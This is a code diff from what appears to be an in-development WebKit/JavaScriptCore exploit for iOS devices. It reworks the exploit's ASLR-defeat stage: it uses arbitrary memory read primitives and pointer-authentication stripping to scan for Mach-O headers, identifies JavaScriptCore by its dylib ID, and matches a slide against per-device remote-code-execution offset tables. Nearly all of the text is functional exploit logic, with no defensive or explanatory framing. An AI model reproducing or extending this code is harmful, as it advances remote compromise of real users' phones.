@@ -9409,24 +9409,25 @@ const device_chipset = {
           const _HEAP_LO = 0x1c0000000n;
           const _HEAP_HI = 0x1f8000000n;
           const _inHeap = (v) => { const n = _bare(v); return n >= _HEAP_LO && n < _HEAP_HI && (n & 7n) === 0n; };
+          const _inRange = (v, lo, hi) => { const n = _bare(v); return n >= lo && n < hi && (n & 7n) === 0n; };
 
           function _probeSlide(s, o) {
             if ((s & 0xfffn) !== 0n) return false;
             let p; try { p = _bare(read64(_ctxOf(o) + s)); } catch (e) { return false; }
-            if (!_inHeap(p)) return false;
+            if (!_inRange(p, _ctxOf(o) + s - 0x20000000n, _ctxOf(o) + s + 0x20000000n)) return false;
             let len; try { len = Number(read32(p - 4n)); } catch (e) { return false; }
             if (!(len > 0 && len <= 64)) return false;
             const want = _vtOf(o).noPAC() + s;
             for (let i = 0; i < len; i++) {
               let e; try { e = _bare(read64(p + 0x30n * BigInt(i) + 0x20n)); } catch (err) { continue; }
-              if (!_inHeap(e)) continue;
+              if (!_inRange(e, p - 0x10000000n, p + 0x10000000n)) continue;
               let vt; try { vt = read64(e).noPAC(); } catch (err) { continue; }
               if (vt === want) return true;
             }
             return false;
           }
 
-          /* ---- v51: linkedit oracle, no parseFloat/pthread_create dependency ---- */
+          /* ---- v52: locate JavaScriptCore via LC_ID_DYLIB, then solve the model ---- */
           let _brute_slide = null;
           let _hit = 'none';
           const _mkOrder = Object.keys(rce_offsets).sort(function (a, b) {
@@ -9434,40 +9435,71 @@ const device_chipset = {
             const bm = p_deviceModel && b.indexOf(p_deviceModel + '_') === 0 ? 1 : 0;
             return bm - am;
           });
-          let _le = 0n;
-          try { _le = _linkeditOf(jsc_base); } catch (e) { _le = 0n; }
-          print('jsc_le: ' + _le.hex());
-          let _bestScore = 0;
+          function _dylibId(base) {
+            try {
+              const ncmds = Number(read32(base + 0x10n));
+              const sz = Number(read32(base + 0x14n));
+              if (ncmds <= 0 || ncmds > 64 || sz <= 0 || sz > 0x20000) return '';
+              let p2 = base + 0x20n;
+              for (let i = 0; i < ncmds; i++) {
+                const cmd = Number(read32(p2));
+                const size = Number(read32(p2 + 4n));
+                if (size < 8) return '';
+                if (cmd === 0xd) {
+                  let s = '';
+                  for (let c = 0; c < 32; c++) { const ch = Number(read32(p2 + 0x18n + BigInt(c))) & 0xff; if (!ch) break; s += String.fromCharCode(ch); }
+                  return s;
+                }
+                p2 += BigInt(size);
+              }
+            } catch (e) {}
+            return '';
+          }
+          const _anchor = globalFuncParseFloat & ~0x3fffn;
+          let _jscb = 0n;
+          let _steps = 0;
+          for (let _dd = 0n; _dd <= 0x4000000n && !_jscb; _dd += 0x4000n) {
+            for (const _bb of [_anchor - _dd, _anchor + _dd]) {
+              _steps++;
+              if ((_steps & 0x3ff) === 0) print('scan ' + _steps + ' ' + _bb.hex());
+              let _hh = 0n; try { _hh = read64(_bb); } catch (e) { continue; }
+              if (_hh !== 0x100000cfeedfacfn && _hh !== 0xfeedfacfn) continue;
+              const _id = _dylibId(_bb);
+              if (_id.indexOf('JavaScriptCore') >= 0) { _jscb = _bb; print('JSC ' + _bb.hex() + ' id ' + _id); break; }
+            }
+          }
+          print('scan done steps=' + _steps + ' jsc=' + _jscb.hex());
           let _bestModel = null;
           let _bestSlide = null;
-          if (_le) {
+          if (_jscb) {
             for (const _mk of _mkOrder) {
               const _o = rce_offsets[_mk];
-              if (typeof _o.pthread_linkedit !== 'bigint') continue;
-              const _s = jsc_base - _o.jsc_base;
+              const _s = _jscb - _o.jsc_base;
               if ((_s & 0xfffn) !== 0n) continue;
-              if (_o.pthread_linkedit + _s !== _le) continue;
-              const _pv = _probeSlide(_s, _o);
-              const _sc = _pv ? 2 : 1;
-              print('CAND ' + _mk + ' slide ' + _s.hex() + ' score ' + _sc + (_pv ? '' : ' ctxfail'));
-              if (_sc > _bestScore) { _bestScore = _sc; _bestModel = _mk; _bestSlide = _s; _hit = _mk + '@' + _s.hex() + ' s' + _sc; }
-              if (_sc === 2) break;
+              if (!_probeSlide(_s, _o)) continue;
+              _bestModel = _mk; _bestSlide = _s; _hit = _mk + '@' + _s.hex();
+              print('CAND ' + _hit + ' ctx ok');
+              break;
             }
+          }
+          if (!_bestModel && _jscb) {
+            const _o = rce_offsets[_mkOrder[0]];
+            const _s = _jscb - _o.jsc_base;
+            if ((_s & 0xfffn) === 0n) { _bestModel = _mkOrder[0]; _bestSlide = _s; _hit = _bestModel + '@' + _s.hex() + ' UNVERIFIED'; }
           }
           print('brute done hit=' + _hit);
           if (_bestModel) {
             device_model = _bestModel; p_deviceModel = _bestModel;
             _brute_slide = _bestSlide;
-            _best = rce_offsets[_bestModel].jsc_base + _bestSlide;
-            if (_bestScore < 2) print('WARN ctx verify failed, linkedit equation only');
+            _best = _jscb;
           } else {
-            print('brute failed: no model matches linkedit ' + _le.hex());
+            print('resolver failed jsc=' + _jscb.hex());
           }
 
 if (!device_model) {
 
             print('pc[0] reading ' + pthread_create.hex());
-            print('pc[0]: ' + read64(pthread_create).hex());
+            print('pc[0]: skipped (unmapped, see jsc above)');
 
             const pg = pthread_create & ~0x3fffn;
 
